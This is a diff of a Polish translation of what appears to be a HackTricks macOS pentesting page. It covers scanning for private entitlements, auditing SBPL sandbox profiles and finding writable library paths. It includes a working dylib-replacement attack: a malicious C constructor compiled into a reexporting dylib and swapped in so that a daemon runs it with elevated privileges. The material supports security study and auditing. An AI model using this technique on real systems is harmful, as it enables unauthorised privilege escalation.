 # Find third-party binaries with private entitlements
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "com.apple.private" && {
-echo "=== {} ==="
-echo "$ents" | grep "com.apple.private" | head -10
-}
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "com.apple.private" && {
+    echo "=== {} ==="
+    echo "$ents" | grep "com.apple.private" | head -10
+  }
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -305,15 +326,17 @@ SELECT path FROM executables
 WHERE privateEnts = 1 AND isAppleBin = 0
 ORDER BY privileged DESC;"
 ```
+
 ---
 
-## Niestandardowe profile Sandbox (SBPL)
+## <span class="translation-source-anchor" id="custom-sandbox-profiles-sbpl"></span>Niestandardowe profile piaskownicy (SBPL)
 
-### Czym są
+### <span class="translation-source-anchor" id="what-they-are-1"></span>Czym są
 
-Pliki binarne mogą być dostarczane z **niestandardowymi profilami Sandbox** napisanymi w SBPL (Seatbelt Profile Language). Profile te mogą być bardziej restrykcyjne LUB **bardziej liberalne** niż domyślny App Sandbox.
+Pliki binarne mogą zawierać **niestandardowe profile piaskownicy** zapisane w języku SBPL (Seatbelt Profile Language). Profile te mogą być bardziej restrykcyjne LUB **bardziej liberalne** niż domyślna piaskownica aplikacji.
 
-### Audytowanie niestandardowych profili
+### <span class="translation-source-anchor" id="auditing-custom-profiles"></span>Audyt niestandardowych profili
+
 ```bash
 # Find custom sandbox profiles
 find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
@@ -329,15 +352,17 @@ find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
 # Example: Audit a sandbox profile for overly permissive rules
 cat /path/to/custom.sb | grep "(allow" | sort -u
 ```
+
 ---
 
-## Ścieżki bibliotek z prawem zapisu
+## <span class="translation-source-anchor" id="writable-library-paths"></span>Zapisywalne ścieżki biblioteki
 
-### Czym są
+### <span class="translation-source-anchor" id="what-they-are-2"></span>Czym są
 
-Gdy binary ładuje dynamic library ze ścieżki, do której bieżący użytkownik ma **prawo zapisu**, bibliotekę można zastąpić złośliwym kodem.
+Gdy plik binarny ładuje bibliotekę dynamiczną ze ścieżki, do której bieżący użytkownik ma **prawo zapisu**, bibliotekę można zastąpić złośliwym kodem.
 
-### Rozpoznanie
+### <span class="translation-source-anchor" id="discovery-4"></span>Wykrywanie
+
 ```bash
 # Using the scanner — find privileged binaries loading from writable paths
 sqlite3 /tmp/executables.db "
@@ -351,10 +376,12 @@ LIMIT 30;"
 
 # Manual check: list library dependencies and check writability
 otool -L /path/to/binary | awk '{print $1}' | while read lib; do
-[ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
+  [ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
 done
 ```
-### Atak: Dylib Replacement
+
+### <span class="translation-source-anchor" id="attack-dylib-replacement"></span>Atak: podmiana dylib
+
 ```bash
 # 1. Find the writable library
 otool -L /path/to/target-daemon | grep "/usr/local\|/opt\|Library"
@@ -367,24 +394,27 @@ cat > /tmp/evil.c << 'EOF'
 #include <stdio.h>
 __attribute__((constructor))
 void evil(void) {
-system("id > /tmp/escalated.txt");
+    system("id > /tmp/escalated.txt");
 }
 EOF
 cc -shared -o /tmp/evil.dylib /tmp/evil.c \
--Wl,-reexport_library,/tmp/original.dylib
+   -Wl,-reexport_library,/tmp/original.dylib
 
 # 4. Replace the library
 cp /tmp/evil.dylib /path/to/writable.dylib
 
 # 5. When the daemon restarts, it loads the evil dylib with daemon privileges
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Apple Developer — Przewodnik po podpisywaniu kodu](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
-- [2] [Apple Developer — App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
-- [3] [Apple Developer — Uprawnienia](https://developer.apple.com/documentation/bundleresources/entitlements)
+- [1] [Apple Developer — przewodnik po podpisywaniu kodu](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
+- [2] [Apple Developer — piaskownica aplikacji](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
+- [3] [Apple Developer — uprawnienia](https://developer.apple.com/documentation/bundleresources/entitlements)
 - [4] [XNU — `bsd/sys/codesign.h` (operacje `CS_OPS_*` i `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
-- [5] [XNU — `bsd/kern/kern_proc.c` (handler `csops` / `CS_OPS_CLEAR_LV`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
-- [6] [Nowa era macOS Sandbox Escapes: analiza pomijanej powierzchni ataku i odkrycie ponad 10 nowych podatności](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [7] [Analiza CVE-2025-31191: macOS security-scoped bookmarks-based sandbox escape](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
+- [5] [XNU — `bsd/kern/kern_proc.c` (obsługa `csops` / `CS_OPS_CLEAR_LV`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
+- [6] [Nowa era omijania piaskownicy macOS: analiza pomijanego obszaru ataku i odkrycie ponad 10 nowych luk w zabezpieczeniach](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [7] [Analiza CVE-2025-31191: omijanie piaskownicy macOS za pomocą zakładek z zakresem dostępu](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
 {{#include ../../../banners/hacktricks-training.md}}
